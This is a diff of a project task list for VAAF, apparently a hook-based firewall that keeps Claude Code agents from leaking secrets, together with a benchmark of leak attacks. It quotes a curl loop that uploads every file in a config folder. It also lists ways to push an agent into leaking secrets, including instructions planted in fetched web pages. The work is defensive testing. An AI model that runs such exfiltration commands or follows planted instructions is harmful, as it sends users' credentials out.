@@ -56,6 +56,18 @@ Stop and ask before:
   Needs: nothing. Done when: tests show the helper-report leak passes with the flag off and is blocked with it on.
   Done: `propagation` in the policy (`src/VAAF/claude_firewall.py`, `claude_policy.py`), tests for eight routes with the flag on and off, one against real Claude Code, and `python -m verification.model_check --per-agent`. Limit: the baseline still denies messages to unknown recipients and remote helpers, because those are checks on a single agent.
 
+- [x] **1.6 Searches that hit a secret file**
+  Found with the scenario `benign-raise-timeout`: a search over the whole project also returns a line from `.env`, and from then on the agent cannot use the network, although it never needed the secret. This happens with the shipped settings too. Options to look at: keep secret files out of searches before they run, or tell the agent to repeat the search without them.
+  Needs: owner decision, because it changes what gets blocked. Done when: the scenario passes with the shipped settings, and no leak test gets weaker.
+  Done: lines from secret files are taken out of search results before the agent sees them (`without_secret_lines`, sent back as `updatedToolOutput`), and the agent is told what is missing. If the result cannot be cleaned, the agent becomes sensitive as before. Also fixed: the output of a failed search was not checked at all. Limits: relies on Claude Code using the replacement (checked with 2.1.354).
+
+- [x] **1.7 Wildcards and whole folders**
+  Found with the scenario `single-command-all-config`: `for f in config/*; do curl ... @$f; done` sent a secret, because no secret file was named.
+  Done: `src/VAAF/claude_files.py` looks up which files a wildcard, `tar`, `zip`, `scp`, `rsync` or `grep -h` means, and adds them to the hook event before the decision, which still depends only on its input. `--exclude=.env` no longer counts as reading `.env`. Limits: `find -exec`, `xargs`, brace expansion and scripts are not covered, and files can change between the lookup and the command.
+
+- [x] **1.8 Wrong blocks found by the benign scenarios**
+  Done: a project in a folder such as `secret-santa` is no longer a secret as a whole; words such as `client_credentials` in a command only count if there is such a file; `git -c name=value commit -m "..."` is recognised as a commit. With the shipped settings, all 60 benign scenarios can be completed (scripted model).
+
 ## M2: Leak benchmark
 
 - [x] **2.1 Canaries and a capture server**
@@ -68,15 +80,17 @@ Stop and ask before:
   Needs: 2.1. Done when: the validator rejects malformed scenarios, with tests.
   Done: `bench/scenario.py` (`python -m bench.scenario`), described in `bench/scenarios/README.md`. TOML files, with placeholders for secrets and for the capture server. Attacks that name another server are refused. Limits: a server name with an unusual ending and no `http://` is not recognised, and the validator cannot tell whether an attack is likely to work.
 
-- [ ] **2.3 Scenarios**
+- [x] **2.3 Scenarios**
   About 40 attacks spread across these routes: helper reports back, helper inherits from parent, shared file, agent message, single Bash command, instructions inside a fetched web page (served by the capture server). About 60 benign coding tasks that touch the network or Bash without secrets. Attack prompts must target only the local capture server.
   Note from 2.1: Claude Code's `WebFetch` always switches to HTTPS, so the capture server has a test certificate per run (owner decision). Start Claude Code with `CaptureServer.client_environment()`, or leaks through `WebFetch` are missed. Other programs do not trust the certificate, so give them the `http://` address.
+  Done: 40 attacks (at least 6 per route) and 60 benign tasks. Each was played in real Claude Code with a scripted model: without VAAF every attack leaks and every task can be done. In five attacks the secret is in a file that VAAF does not recognise, on purpose. `tests/scenario_solutions.json` has a reference solution for every benign task, and a test checks that it is needed and enough. Limit: whether a real model goes along with the attacks is not known before the benchmark runs.
   Needs: 2.2. Done when: all pass the validator and each route has at least 5 attacks.
 
 - [ ] **2.4 Runner**
   Runs each scenario in a fresh temp project through Claude Code's non-interactive mode, under three setups (no VAAF, `propagation: false`, full VAAF), N repeats each. Records leak/no leak, blocked or not, benign task success, and hook latency. Supports `--only`, `--repeats`, `--dry-run`, and resuming.
   Note from 1.5: the shipped policy refuses to open secret files (`"sensitive_read": "deny"`) in both VAAF setups, so attacks that start with a direct read would look the same in both. Compare them with `"sensitive_read": "track"`, and measure the shipped policy as a separate setup.
   Note from 2.2: `Scenario.filled_in()` gives the prompt, files and pages of one run. The runner still has to evaluate the `success` checks, and should run `python` in a `command` check with its own interpreter.
+  Note from 2.3: put VAAF's hooks into a settings file outside the project (`claude --settings FILE`), or write the same files in all setups. Otherwise the project differs between setups. Success checks: `bench/evaluate.py`.
   Needs: 1.2, 1.5, 2.3. Done when: `--dry-run` works end to end and a 3-scenario smoke run is documented. **Ask the owner before any full run.**
 
 - [ ] **2.5 Results report**
